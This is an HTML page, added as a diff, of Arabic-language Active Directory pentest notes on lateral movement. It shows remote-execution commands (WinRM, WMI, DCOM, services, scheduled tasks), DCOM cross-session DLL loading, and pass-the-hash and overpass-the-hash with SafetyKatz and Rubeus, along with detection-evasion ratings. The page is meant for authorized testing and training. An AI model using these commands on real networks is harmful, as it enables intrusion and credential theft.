@@ -1,0 +1,274 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Lateral Movement | نوتات AD</title>
+<meta name="description" content="تتنقّل من جهاز لجهاز وتعيد استخدام الـ credentials لحد ما توصل لأدمن الدومين.">
+<link rel="alternate" hreflang="en" href="en/AD-Lateral-Movement.html">
+<meta property="og:type" content="website">
+<meta property="og:title" content="Lateral Movement | نوتات AD">
+<meta property="og:description" content="تتنقّل من جهاز لجهاز وتعيد استخدام الـ credentials لحد ما توصل لأدمن الدومين.">
+<meta property="og:url" content="https://f0xk3y.github.io/AD-Notes/AD-Lateral-Movement.html">
+<meta property="og:image" content="https://f0xk3y.github.io/AD-Notes/docs/share.png">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" href="assets/icon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="assets/site.css">
+<script>try{var t=localStorage.getItem('theme');if(t)document.documentElement.dataset.theme=t}catch(e){}</script>
+</head>
+<body class="note" data-base="" data-ui="{&quot;lang&quot;:&quot;ar&quot;,&quot;copied&quot;:&quot;اتنسخ&quot;,&quot;copyFail&quot;:&quot;انسخ يدوي&quot;,&quot;none&quot;:&quot;مفيش نتايج لـ «{q}». جرّب كلمة أقصر أو الاسم الإنجليزي.&quot;,&quot;other&quot;:&quot;دوّر في النسخة الإنجليزي&quot;,&quot;count&quot;:&quot;{n} نتيجة&quot;,&quot;first&quot;:&quot;أول {m} من {n} نتيجة&quot;,&quot;fail&quot;:&quot;ملف البحث متحمّلش. اتأكد إن فولدر assets جنب الصفحة.&quot;}">
+<svg class="sprite" aria-hidden="true"><symbol id="i-git" viewBox="0 0 16 16"><path fill="currentColor" d="M8 0a8 8 0 0 0-2.53 15.59c.4.07.55-.17.55-.38l-.01-1.49c-2.01.37-2.53-.49-2.69-.94-.09-.23-.48-.94-.82-1.13-.28-.15-.68-.52-.01-.53.63-.01 1.08.58 1.23.82.72 1.21 1.87.87 2.33.66.07-.52.28-.87.51-1.07-1.78-.2-3.64-.89-3.64-3.95 0-.87.31-1.59.82-2.15-.08-.2-.36-1.02.08-2.12 0 0 .67-.21 2.2.82a7.6 7.6 0 0 1 4 0c1.53-1.04 2.2-.82 2.2-.82.44 1.1.16 1.92.08 2.12.51.56.82 1.27.82 2.15 0 3.07-1.87 3.75-3.65 3.95.29.25.54.73.54 1.48l-.01 2.2c0 .21.15.46.55.38A8 8 0 0 0 8 0Z"/></symbol>
+<symbol id="i-search" viewBox="0 0 20 20"><path fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" d="M13.5 13.5 18 18M8.5 15a6.5 6.5 0 1 0 0-13 6.5 6.5 0 0 0 0 13Z"/></symbol>
+<symbol id="i-menu" viewBox="0 0 20 20"><path fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" d="M2 5h16M2 10h16M2 15h16"/></symbol>
+<symbol id="i-theme" viewBox="0 0 20 20"><circle cx="10" cy="10" r="7" fill="none" stroke="currentColor" stroke-width="2"/><path fill="currentColor" d="M10 3a7 7 0 0 1 0 14Z"/></symbol></svg>
+<a class="skip" href="#main">روح للمحتوى</a>
+<header class="bar">
+<button type="button" class="ib menu" aria-expanded="false" aria-controls="nav"><svg aria-hidden="true"><use href="#i-menu"/></svg><span>المحتويات</span></button>
+<a class="brand" href="index.html">نوتات AD</a>
+<button type="button" class="ib find" aria-haspopup="dialog"><svg aria-hidden="true"><use href="#i-search"/></svg><span>ابحث في النوتات</span><kbd>/</kbd></button>
+<button type="button" class="ib theme" aria-label="غيّر الوضع الفاتح أو الغامق" title="غيّر الوضع الفاتح أو الغامق"><svg aria-hidden="true"><use href="#i-theme"/></svg></button>
+<a class="lang" href="en/AD-Lateral-Movement.html" lang="en" hreflang="en">English</a>
+</header>
+<div class="layout">
+<nav id="nav" aria-label="النوتات والأقسام"><ol class="path"><li class="band b1"><span class="held">معاك يوزر عادي</span><ol><li><a class="stop" href="AD-Enumeration-Cheatsheet.html" dir="ltr">Enumeration</a></li><li><a class="stop" href="Windows-Local-PrivEsc.html" dir="ltr">Windows Local PrivEsc</a></li><li><a class="stop" href="AD-Privilege-Escalation.html" dir="ltr">AD Privilege Escalation</a></li></ol></li><li class="band b2"><span class="held">إنت أدمن على جهاز</span><ol><li class="cur"><a class="stop" href="AD-Lateral-Movement.html" aria-current="page" dir="ltr">Lateral Movement</a><ol class="toc"><li><a href="#AD-Lateral-Movement-s2">مفتاح OPSEC</a></li><li><a href="#AD-Lateral-Movement-s3">0. الفكرة: دورة الـ Lateral Movement</a><ol><li><a href="#AD-Lateral-Movement-s4">أنواع الـ Credentials في AD</a></li></ol></li><li><a href="#AD-Lateral-Movement-s5">1. PowerShell Remoting (WinRM)</a><ol><li><a href="#AD-Lateral-Movement-s6">الفكرة</a></li><li><a href="#AD-Lateral-Movement-s7">One-to-One (تفاعلي)</a></li><li><a href="#AD-Lateral-Movement-s8">One-to-Many (Fan-out) — Invoke-Command</a></li></ol></li><li><a href="#AD-Lateral-Movement-s9">2. winrs و WSMan-WinRM (من غير PowerShell)</a><ol><li><a href="#AD-Lateral-Movement-s10">طرق تنفيذ تانية من غير WinRM (WMI / DCOM / Services / Scheduled Tasks)</a></li></ol></li><li><a href="#AD-Lateral-Movement-s11">3. Cross-Session Activation (DCOM في session يوزر تاني)</a></li><li><a href="#AD-Lateral-Movement-s12">4. Hunting: فين الأدمنز؟ (قبل ما تتحرك)</a></li><li><a href="#AD-Lateral-Movement-s13">5. Credential Extraction — نوت مستقلة</a></li><li><a href="#AD-Lateral-Movement-s14">6. إعادة استخدام الـ Credentials: PtH / OverPass-the-Hash / PtT</a><ol><li><a href="#AD-Lateral-Movement-s15">OverPass-the-Hash (OPtH)</a></li><li><a href="#AD-Lateral-Movement-s16">Pass-the-Hash (NTLM)</a></li></ol></li><li><a href="#AD-Lateral-Movement-s18">الكشف والحماية</a></li><li><a href="#AD-Lateral-Movement-s19">المراجع</a></li></ol></li><li><a class="stop" href="AD-Credential-Dumping.html" dir="ltr">Credential Dumping</a></li><li><a class="stop" href="AD-Kerberos-Delegation.html" dir="ltr">Kerberos Delegation</a></li></ol></li><li class="band b3"><span class="held">إنت Domain Admin</span><ol><li><a class="stop" href="AD-Domain-Persistence.html" dir="ltr">Domain Persistence</a></li><li><a class="stop" href="AD-Trusts-Cross-Forest.html" dir="ltr">Trusts and Cross-Forest</a></li></ol></li><li class="band b0"><span class="held">في أي مرحلة</span><ol><li><a class="stop" href="AD-Operational-Tips.html" dir="ltr">Operational Tips</a></li></ol></li></ol></nav>
+<main id="main" tabindex="-1"><article class="prose">
+<h1 id="AD-Lateral-Movement-s1">Active Directory – Lateral Movement</h1>
+<p class="need b2"><span>محتاج تبدأ وإنت:</span> إنت أدمن على جهاز</p>
+
+<blockquote>
+<p class="k k-intro">نوتة الـ Lateral Movement في Active Directory‏:‏ إزاي تتنقّل من جهاز لجهاز وتعيد استخدام الـ credentials (PtH / OPtH / PtT) لحد ما توصل للـ Domain Admin‏.‏ كل تقنية معاها شرح بالعربي‏،‏ الأوامر‏،‏ الأدوات (بادج GitHub)‏،‏ وتقييم OPSEC‏.‏</p>
+<p class="k k-ref"><strong>استخراج الـ credentials نفسه</strong> (LSASS‏،‏ SAM/LSA Secrets‏،‏ Credential Guard‏،‏ DCSync/NTDS.dit) بقى في نوت مستقلة‏:‏ <a href="AD-Credential-Dumping.html">AD-Credential-Dumping</a>‏.‏</p>
+<p class="k k-warn">للاستخدام في اللابات والاختبارات المصرّح بيها فقط‏.‏</p>
+</blockquote>
+<h3 id="AD-Lateral-Movement-s2">مفتاح OPSEC <a class="anchor" href="#AD-Lateral-Movement-s2" aria-label="لينك القسم ده">#</a></h3>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>الرمز</th>
+<th>المعنى</th>
+</tr>
+</thead><tbody><tr>
+<td><span class="sig low" role="img" aria-label="هادي"></span></td>
+<td>هادي — صعب الكشف</td>
+</tr>
+<tr>
+<td><span class="sig med" role="img" aria-label="متوسط"></span></td>
+<td>متوسط — ممكن يتسجّل</td>
+</tr>
+<tr>
+<td><span class="sig high" role="img" aria-label="صاخب"></span></td>
+<td>صاخب — بيتكشف بسهولة (MDI / EDR / SIEM)</td>
+</tr>
+</tbody></table></div>
+<h2 id="AD-Lateral-Movement-s3"><span class="num">0‏.‏</span> الفكرة‏:‏ دورة الـ Lateral Movement <a class="anchor" href="#AD-Lateral-Movement-s3" aria-label="لينك القسم ده">#</a></h2>
+<figure class="diagram" dir="ltr"><pre class="mermaid" dir="ltr">flowchart LR
+    A[جهاز إنت عليه] --&gt; H[Hunting&lt;br/&gt;فين الأدمنز عاملين logon؟&lt;br/&gt;أنا أدمن فين؟]
+    H --&gt; M[Move&lt;br/&gt;PSRemoting / winrs / WMI]
+    M --&gt; E[Extract&lt;br/&gt;LSASS / SAM / LSA Secrets / DPAPI / Tickets]
+    E --&gt; R[Reuse&lt;br/&gt;PtH / OverPass-the-Hash / PtT]
+    R --&gt; A
+    R --&gt; DA[Domain Admin ← DCSync]</pre></figure>
+<p class="k k-note"><strong>الفكرة‏:‏</strong> الـ Lateral Movement دايرة بتتكرر‏:‏ تلاقي جهاز عليه credentials أقوى من اللي معاك ‏←‏ تدخله ‏←‏ تطلّع الـ credentials ‏←‏ تستخدمها تدخل الجهاز اللي بعده‏.‏ كل لفة صلاحياتك بتكبر لحد ما توصل لـ DA‏.‏</p>
+<h3 id="AD-Lateral-Movement-s4">أنواع الـ Credentials في AD <a class="anchor" href="#AD-Lateral-Movement-s4" aria-label="لينك القسم ده">#</a></h3>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>النوع</th>
+<th>مثال</th>
+<th>بيتستخدم إزاي</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>Plaintext Password</strong></td>
+<td><code>P@ssw0rd</code></td>
+<td>أي حاجة (RunAs‏،‏ winrs <code>-p</code>‏،‏ <code>-Credential</code>)</td>
+</tr>
+<tr>
+<td><strong>NTLM Hash</strong></td>
+<td><code>b38ff502...</code></td>
+<td><strong>Pass-the-Hash</strong> (NTLM) أو <strong>OverPass-the-Hash</strong> (Kerberos بـ RC4)</td>
+</tr>
+<tr>
+<td><strong>Kerberos Keys</strong></td>
+<td><code>aes256_hmac 6366...</code></td>
+<td><strong>OverPass-the-Hash</strong> بـ AES (الأهدى)</td>
+</tr>
+<tr>
+<td><strong>Kerberos Tickets</strong></td>
+<td>TGT / TGS (<code>.kirbi</code>)</td>
+<td><strong>Pass-the-Ticket</strong></td>
+</tr>
+<tr>
+<td><strong>Certificates</strong></td>
+<td><code>.pfx</code></td>
+<td><strong>PKINIT</strong> ‏←‏ TGT (+ UnPAC-the-hash)</td>
+</tr>
+</tbody></table></div>
+<h2 id="AD-Lateral-Movement-s5"><span class="num">1‏.‏</span> PowerShell Remoting (WinRM) <a class="anchor" href="#AD-Lateral-Movement-s5" aria-label="لينك القسم ده">#</a></h2>
+<h3 id="AD-Lateral-Movement-s6">الفكرة <a class="anchor" href="#AD-Lateral-Movement-s6" aria-label="لينك القسم ده">#</a></h3>
+<ul>
+<li><strong>PSRemoting</strong> = &quot;psexec على منشطات&quot; بس أهدى وأسرع‏.‏ بيستخدم <strong>WinRM</strong> (تطبيق مايكروسوفت لـ WS-Management)‏.‏</li>
+<li>مفعّل افتراضيًا من <strong>Server 2012</strong> ومعاه استثناء في الـ firewall‏.‏ البورتات‏:‏ <strong>5985 (HTTP)</strong> و <strong>5986 (HTTPS)</strong>‏.‏</li>
+<li>الـ process على الجهاز التاني بيشتغل <strong>high integrity</strong> ‏←‏ بتاخد <strong>shell elevated</strong> على طول (لو إنت أدمن)‏.‏</li>
+<li>محتاج تكون <strong>local admin</strong> على الجهاز (أو عضو في Remote Management Users)‏.‏</li>
+</ul>
+<figure><img src="images/diag-psremoting.png" alt="PowerShell Remoting – الطرق المختلفة" width="1500" height="500" loading="lazy" decoding="async"><figcaption>محتاج local admin (أو Remote Management Users) ‏←‏ Kerberos لـ <code>HTTP/target</code> ‏←‏ <code>wsmprovhost.exe</code> على الهدف (high integrity)‏.‏ <strong>One-to-One</strong> (<code>Enter-PSSession</code>‏،‏ و<code>New-PSSession</code> للـ stateful)‏،‏ <strong>One-to-Many</strong> (<code>Invoke-Command</code> بالتوازي)‏،‏ أو <strong>winrs</strong> على نفس الخدمة من غير PowerShell‏.‏</figcaption></figure>
+<h3 id="AD-Lateral-Movement-s7">One-to-One (تفاعلي) <a class="anchor" href="#AD-Lateral-Movement-s7" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Enter-PSSession -ComputerName dcorp-adminsrv.dollarcorp.moneycorp.local     <span class="c"> # <bdi dir="rtl">shell تفاعلي</bdi></span>
+$sess = New-PSSession -ComputerName dcorp-adminsrv                             <span class="c"> # <bdi dir="rtl">session محفوظة (stateful)</bdi></span>
+Enter-PSSession -Session $sess</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> الـ PSSession <strong>تفاعلية</strong>‏،‏ بتشتغل في process جديد اسمه <strong><code>wsmprovhost.exe</code></strong> على الجهاز البعيد‏،‏ و <strong>stateful</strong> (المتغيرات بتفضل موجودة بين الأوامر)‏.‏</p>
+<h3 id="AD-Lateral-Movement-s8">One-to-Many (Fan-out) — Invoke-Command <a class="anchor" href="#AD-Lateral-Movement-s8" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">أمر / scriptblock على أجهزة كتير بالتوازي</bdi></span>
+Invoke-Command -ScriptBlock {Get-Process} -ComputerName (Get-Content C:\AD\Tools\servers.txt)
+
+<span class="c"># <bdi dir="rtl">سكريبت من ملف عندك</bdi></span>
+Invoke-Command -FilePath C:\scripts\Get-PassHashes.ps1 -ComputerName (Get-Content servers.txt)
+
+<span class="c"># <bdi dir="rtl">function محمّلة عندك محليًا <i>←</i> تتنفذ على الأجهزة البعيدة</bdi></span>
+Invoke-Command -ScriptBlock ${function:Get-PassHashes} -ComputerName (Get-Content servers.txt)
+Invoke-Command -ScriptBlock ${function:Get-PassHashes} -ComputerName (Get-Content servers.txt) -ArgumentList &lt;arg&gt;  <span class="c"> # <bdi dir="rtl">positional args بس</bdi></span>
+
+<span class="c"># <bdi dir="rtl">أوامر stateful بـ Invoke-Command</bdi></span>
+$Sess = New-PSSession -ComputerName Server1
+Invoke-Command -Session $Sess -ScriptBlock {$Proc = Get-Process}
+Invoke-Command -Session $Sess -ScriptBlock {$Proc.Name}</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> <code>Invoke-Command</code> <strong>مش تفاعلي</strong> وبينفّذ <strong>بالتوازي</strong> على كل الأجهزة‏.‏ بيدعم <code>-Credential</code> (يوزر/باسورد)‏،‏ الـ disconnected sessions‏،‏ والـ background jobs‏.‏ <code>${function:Name}</code> بيبعت كود الـ function نفسها للجهاز البعيد — مش محتاج تنسخ ملفات‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> PSRemoting بيدعم <strong>system-wide transcripts</strong> و <strong>deep Script Block Logging</strong> — كل اللي بتكتبه ممكن يتسجّل على الجهاز البعيد‏.‏ Event <strong>4624</strong> (logon type 3) و <strong>wsmprovhost.exe</strong> كـ parent process‏.‏</p>
+<h2 id="AD-Lateral-Movement-s9"><span class="num">2‏.‏</span> winrs و WSMan-WinRM (من غير PowerShell) <a class="anchor" href="#AD-Lateral-Movement-s9" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/bohops/WSMan-WinRM"><svg aria-hidden="true"><use href="#i-git"/></svg>bohops/WSMan-WinRM</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>winrs -r:dcorp-mgmt cmd                                    <span class="c"> # <bdi dir="rtl">shell بالـ session الحالية (Kerberos)</bdi></span>
+winrs -r:dcorp-mgmt cmd /c &quot;set computername &amp;&amp; set username&quot;
+winrs -remote:server1 -u:server1\administrator -p:&lt;PASSWORD&gt; hostname  <span class="c"> # <bdi dir="rtl">credentials صريحة</bdi></span>
+$null | winrs -r:dcorp-mgmt &quot;&lt;command&gt;&quot;                    <span class="c"> # <bdi dir="rtl">من reverse shell: $null بيحل مشكلة الـ output redirection</bdi></span>
+
+WSMan-WinRM.exe &lt;hostname&gt; &quot;&lt;command&gt;&quot; &lt;domain\username&gt; &lt;password&gt;    <span class="c"> # <bdi dir="rtl">credentials صريحة</bdi></span>
+WSMan-WinRM.exe &lt;hostname&gt; &quot;&lt;command&gt;&quot;                                 <span class="c"> # <bdi dir="rtl">بالـ session الحالية</bdi></span></code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong></p>
+<ul>
+<li><strong>winrs</strong> بيستخدم نفس بورت WinRM (5985) بس <strong>من غير PowerShell</strong> ‏←‏ مفيش transcripts ولا Script Block Logging على الجهاز البعيد‏.‏</li>
+<li><strong>WSMan-WinRM</strong> بيستخدم الـ COM object <strong><code>WSMAN.Automation</code></strong> وبينادي <strong><code>Win32_Process.Create</code></strong> (WMI) عن طريق WinRM ‏←‏ process جديد على الجهاز البعيد‏.‏ الكورس بيستخدم نسخة معدّلة بترجّع الـ output وبتقبل credentials‏.‏</li>
+<li class="k k-tip">استخدم <strong><code>set username</code></strong> و <strong><code>set computername</code></strong> بدل <code>whoami.exe</code> و <code>hostname.exe</code> — متغيرات بيئة بدل تشغيل binaries بتتراقب‏.‏</li>
+</ul>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> / <span class="sig med" role="img" aria-label="متوسط"></span> أهدى من PSRemoting من ناحية الـ logging‏،‏ بس الكورس بينبّه إن <strong>winrs ممكن يتكشف بـ MDI</strong>‏.‏ والـ logon نفسه (4624) بيتسجّل‏.‏</p>
+<h3 id="AD-Lateral-Movement-s10">طرق تنفيذ تانية من غير WinRM (WMI / DCOM / Services / Scheduled Tasks) <a class="anchor" href="#AD-Lateral-Movement-s10" aria-label="لينك القسم ده">#</a></h3>
+<p class="k k-note">لو WinRM مقفول أو متراقب‏،‏ فيه طرق تانية للتنفيذ عن بُعد (كلها محتاجة local admin على الهدف)‏:‏</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">── WMI (بورت 135 + dynamic) ──</bdi></span>
+Invoke-WmiMethod -ComputerName &lt;target&gt; -Class Win32_Process -Name Create -ArgumentList &quot;cmd /c &lt;command&gt;&quot;
+wmic /node:&lt;target&gt; /user:&lt;DOMAIN\user&gt; process call create &quot;cmd /c &lt;command&gt;&quot;
+impacket-wmiexec &lt;DOMAIN&gt;/&lt;user&gt;@&lt;target&gt;                     <span class="c"> # <bdi dir="rtl">من Linux – shell تفاعلي (أهدى، مفيش service)</bdi></span>
+
+<span class="c"># <bdi dir="rtl">── DCOM (بورت 135) – تشغيل عبر COM objects ──</bdi></span>
+$dcom = [activator]::CreateInstance([type]::GetTypeFromProgID(&quot;MMC20.Application&quot;,&quot;&lt;target&gt;&quot;))
+$dcom.Document.ActiveView.ExecuteShellCommand(&quot;cmd&quot;,$null,&quot;/c &lt;command&gt;&quot;,&quot;7&quot;)
+<span class="c">#  <bdi dir="rtl">COM objects تانية بتنفّذ: ShellWindows، ShellBrowserWindow، Excel.Application (DDE)</bdi></span>
+
+<span class="c"># <bdi dir="rtl">── Services (بورت 445 – SCM) ──</bdi></span>
+sc.exe \\&lt;target&gt; create &lt;svcname&gt; binPath= &quot;cmd /c &lt;command&gt;&quot;
+sc.exe \\&lt;target&gt; start &lt;svcname&gt;
+impacket-psexec / impacket-smbexec &lt;DOMAIN&gt;/&lt;user&gt;@&lt;target&gt;  <span class="c"> # <bdi dir="rtl">من Linux</bdi></span>
+
+<span class="c"># <bdi dir="rtl">── Scheduled Tasks (بورت 445/135) ──</bdi></span>
+schtasks /create /S &lt;target&gt; /TN &lt;name&gt; /TR &quot;&lt;command&gt;&quot; /SC ONCE /ST 00:00 /RU SYSTEM
+schtasks /run /S &lt;target&gt; /TN &lt;name&gt;
+schtasks /delete /S &lt;target&gt; /TN &lt;name&gt; /F</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> الترتيب من الأهدى للأصخب تقريبًا‏:‏ <strong>WMI (<code>wmiexec</code>)</strong> و <strong>DCOM</strong> (مفيش service بيتعمل) ‏←‏ <strong>Scheduled Tasks</strong> ‏←‏ <strong>Services (<code>psexec</code>/<code>sc</code>)</strong> اللي بتعمل service جديد (Event 7045 = صاخب جدًا)‏.‏ الـ DCOM مفيد لأنه بيستخدم بورت 135 بس وبيتنفّذ تحت process شرعي (<code>mmc.exe</code> / <code>explorer.exe</code>)‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> <code>psexec</code>/<code>sc create</code> (service + 7045)‏.‏ <span class="sig med" role="img" aria-label="متوسط"></span> <code>schtasks</code> (4698) و WMI (Event 4688 بـ parent <code>WmiPrvSE.exe</code>)‏.‏ <span class="sig med" role="img" aria-label="متوسط"></span> DCOM (child غريب تحت <code>mmc.exe</code>)‏.‏</p>
+<h2 id="AD-Lateral-Movement-s11"><span class="num">3‏.‏</span> Cross-Session Activation (DCOM في session يوزر تاني) <a class="anchor" href="#AD-Lateral-Movement-s11" aria-label="لينك القسم ده">#</a></h2>
+<p class="k k-note"><strong>الفكرة‏:‏</strong> (اسمها في MSDN‏:‏ <em>Session-to-Session Activation with a Session Moniker</em>) — بتسمح تعمل <strong>COM object جوه logon session تانية</strong> غير بتاعتك‏.‏ الـ COM classes اللي الـ activation mode بتاعها <strong>&quot;RunAs Interactive User&quot;</strong> بتشتغل <strong>بصلاحيات اليوزر اللي عامل logon على الجهاز</strong>‏.‏</p>
+<figure><img src="images/diag-cross-session.png" alt="Cross-Session Activation – DCOMRunAs" width="1500" height="669" loading="lazy" decoding="async"><figcaption>(1) أدمن على الجهاز‏:‏ <code>VERSION.dll</code> في فولدر Windows Photo Viewer ‏←‏ (2) <code>qwinsta</code> ‏←‏ session ID بتاع الضحية ‏←‏ (3-4) <code>DCOMRunAs</code> بيعمل activate لـ <code>PhotoAcqHWEventHandler</code> <strong>جوه session الضحية</strong> ‏←‏ (5) <code>rundll32</code> بيحمّل الـ DLL ‏←‏ الكود بيشتغل بـ token الضحية‏.‏</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>qwinsta /server:&lt;hostname&gt;                                  <span class="c"> # <bdi dir="rtl">الـ sessions اللي على الجهاز البعيد + الـ IDs</bdi></span>
+DCOMRunAs.exe &lt;session id&gt; 00F2B433-44E4-4D88-B2B0-2698A0A91DBA &lt;hostname&gt;</code></pre></div>
+<p class="k k-note"><strong>إزاي بيشتغل‏:‏</strong> الأداة بتعمل activate لـ COM class <strong><code>PhotoAcqHWEventHandler</code></strong> جوه session اليوزر المستهدف‏.‏ الـ class دي بتشغّل <code>rundll32.exe</code> اللي بيحمّل DLLs منها <code>C:\Program Files\Windows Photo Viewer\VERSION.dll</code> ‏←‏ لو حطيت DLL (proxied) في المكان ده (محتاج admin على الجهاز)‏،‏ الكود بتاعك <strong>يشتغل في session اليوزر</strong> (مثلًا أدمن دومين عامل RDP) — من غير ما تلمس LSASS خالص‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> كتابة DLL في <code>Program Files</code> + <code>rundll32</code> بـ parent غريب ممكن يتراقب‏،‏ بس بتتجنّب dump الـ LSASS (أكتر حاجة متراقبة)‏.‏</p>
+<h2 id="AD-Lateral-Movement-s12"><span class="num">4‏.‏</span> Hunting‏:‏ فين الأدمنز؟ (قبل ما تتحرك) <a class="anchor" href="#AD-Lateral-Movement-s12" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/Leo4j/Invoke-SessionHunter"><svg aria-hidden="true"><use href="#i-git"/></svg>Leo4j/Invoke-SessionHunter</a>
+<a class="tool" dir="ltr" href="https://github.com/PowerShellMafia/PowerSploit"><svg aria-hidden="true"><use href="#i-git"/></svg>PowerShellMafia/PowerSploit</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>. C:\AD\Tools\Invoke-SessionHunter.ps1
+Invoke-SessionHunter -NoPortScan -RawResults | select Hostname,UserSession,Access
+Invoke-SessionHunter -NoPortScan -RawResults -Targets C:\AD\Tools\servers.txt | select Hostname,UserSession,Access  <span class="c"> # <bdi dir="rtl">أهدى</bdi></span>
+
+Find-DomainUserLocation         <span class="c"> # <bdi dir="rtl">PowerView: فين أعضاء Domain Admins عاملين logon</bdi></span>
+Find-PSRemotingLocalAdminAccess <span class="c"> # <bdi dir="rtl">أنا أدمن على أنهي أجهزة</bdi></span></code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> <strong>Invoke-SessionHunter</strong> بيقرا الـ sessions من <strong>Remote Registry</strong> (شغالة افتراضيًا) ومش محتاج admin على الأجهزة البعيدة‏.‏ عمود <code>Access</code> بيقولك إنت أدمن على الجهاز ولا لأ‏.‏ التفاصيل الكاملة للـ hunting في نوتة <strong>AD-Enumeration-Cheatsheet</strong>‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> على كل الدومين (MDI بيعرفه) — <span class="sig med" role="img" aria-label="متوسط"></span> لو حددت ليستة أجهزة بـ <code>-Targets</code>‏.‏</p>
+<h2 id="AD-Lateral-Movement-s13"><span class="num">5‏.‏</span> Credential Extraction — نوت مستقلة <a class="anchor" href="#AD-Lateral-Movement-s13" aria-label="لينك القسم ده">#</a></h2>
+<p class="k k-note">بعد الـ <strong>Hunting</strong> (قسم 4 فوق)‏،‏ الخطوة اللي بعدها إنك <strong>تطلّع الـ credentials</strong> من الجهاز اللي وصلته (LSASS‏،‏ SAM/LSA Secrets‏،‏ Service Tickets‏،‏ أو DCSync/NTDS.dit من الـ DC كله)‏.‏ التفاصيل دي اتنقلت لنوت مستقلة عشان حجمها‏:‏ <strong><a href="AD-Credential-Dumping.html">AD-Credential-Dumping</a></strong>‏.‏</p>
+<p>بعد ما تطلّع الـ credentials‏،‏ ارجع هنا لقسم <strong>6</strong> تحت عشان تعيد استخدامها (PtH / OverPass-the-Hash / PtT) وتكمل الدايرة‏.‏</p>
+<h2 id="AD-Lateral-Movement-s14"><span class="num">6‏.‏</span> إعادة استخدام الـ Credentials‏:‏ PtH / OverPass-the-Hash / PtT <a class="anchor" href="#AD-Lateral-Movement-s14" aria-label="لينك القسم ده">#</a></h2>
+<figure class="diagram" dir="ltr"><pre class="mermaid" dir="ltr">flowchart TD
+    H[NTLM hash] --&gt;|NTLM auth مباشرة| PTH[Pass-the-Hash&lt;br/&gt;sekurlsa::pth – حسابات محلية / DSRM]
+    H --&gt;|AS-REQ بـ RC4| OPTH[OverPass-the-Hash&lt;br/&gt;TGT Kerberos]
+    K[AES256 key] --&gt;|AS-REQ بـ AES – الأهدى| OPTH
+    OPTH --&gt; TGT[TGT]
+    T[Ticket .kirbi / base64] --&gt; PTT[Pass-the-Ticket]
+    TGT --&gt; ACC[وصول لأي خدمة كـ اليوزر ده]
+    PTT --&gt; ACC</pre></figure>
+<figure><img src="images/diag-cred-reuse.png" alt="كل نوع credential بيعمل إيه" width="1500" height="496" loading="lazy" decoding="async"><figcaption>Plaintext ‏←‏ أي حاجة‏.‏ NT hash ‏←‏ <strong>PtH</strong> (NTLM) أو <strong>OPtH</strong> (TGT بـ RC4 – أعلى صوت)‏.‏ AES256 ‏←‏ <strong>OPtH</strong> بـ <code>/opsec</code> (شكله طبيعي)‏.‏ Ticket ‏←‏ <strong>PtT</strong>‏.‏ Certificate ‏←‏ <strong>PKINIT</strong> ‏←‏ TGT + NT hash‏.‏</figcaption></figure>
+<h3 id="AD-Lateral-Movement-s15">OverPass-the-Hash (OPtH) <a class="anchor" href="#AD-Lateral-Movement-s15" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">mimikatz / SafetyKatz – محتاج elevation</bdi></span>
+SafetyKatz.exe &quot;sekurlsa::pth /user:administrator /domain:dollarcorp.moneycorp.local /aes256:&lt;aes256keys&gt; /run:cmd.exe&quot; &quot;exit&quot;
+
+<span class="c"># <bdi dir="rtl">Rubeus – مش محتاج elevation (بيحط التذكرة في الـ session الحالية)</bdi></span>
+Rubeus.exe asktgt /user:administrator /rc4:&lt;ntlmhash&gt; /ptt
+
+<span class="c"># <bdi dir="rtl">Rubeus – محتاج elevation (process جديد مخفي – الأفضل)</bdi></span>
+Rubeus.exe asktgt /user:administrator /aes256:&lt;aes256keys&gt; /opsec /createnetonly:C:\Windows\System32\cmd.exe /show /ptt</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong></p>
+<ul>
+<li><strong>OPtH</strong> = تستخدم الـ hash أو الـ AES key عشان تطلب <strong>TGT Kerberos حقيقي</strong> ‏←‏ بعد كده كل حاجة Kerberos عادي‏.‏</li>
